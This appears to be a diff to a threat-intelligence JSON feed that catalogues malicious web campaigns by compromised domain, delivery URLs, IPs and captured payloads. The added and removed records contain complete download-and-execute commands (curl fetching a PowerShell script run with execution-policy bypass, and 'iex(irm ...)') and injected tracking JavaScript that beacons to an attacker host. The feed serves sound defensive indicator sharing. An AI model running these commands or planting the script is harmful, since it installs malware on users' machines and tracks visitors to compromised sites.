@@ -1,5 +1,53 @@
 [
   {
+    "UrlDomain": "kohlshop.us",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "whatsjsme.com",
+      "document.head.appendchild"
+    ],
+    "PayloadUrl": [
+      "https://whatsjsme.com",
+      "https://gldenllc.com/epu8z"
+    ],
+    "IP": [
+      "104.21.32.1"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797422929966",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797422929968",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fkohlshop.us%2f&amp;ref=&amp;_=1797422931336",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fkohlshop.us%2f&amp;ref=&amp;_=1797422931371",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=click&amp;note=&amp;page=https%3a%2f%2fkohlshop.us%2f&amp;ref=&amp;_=1797422936996",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\",
+      "https://whatsjsme.com"
+    ],
+    "ReportId": "cmxq37luo01550omlynvplhua",
+    "ScannedAt": "2026-12-16T12:09:01.354000+00:00"
+  },
+  {
     "UrlDomain": "whitestone.com.az",
     "DeliveryUrl": [
       "1trues.com"
@@ -5953,36 +6001,5 @@
     ],
     "ReportId": "cmxhl0ty701fg0oml6ixvw98n",
     "ScannedAt": "2026-12-10T13:17:42.717000+00:00"
-  },
-  {
-    "UrlDomain": "www.heenacreation.co.in",
-    "DeliveryUrl": [
-      "workbrfr.com",
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "IP": [
-      "103.133.215.148"
-    ],
-    "Related": [
-      {
-        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29948418",
-        "Type": "Reference"
-      },
-      {
-        "Value": "ehoieaeetoold.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ehoieaeetoold.com/h"
-    ],
-    "ReportId": "cmxhj2gf801d20omlrnrnekb2",
-    "ScannedAt": "2026-12-10T12:22:59.206000+00:00"
   }
 ]
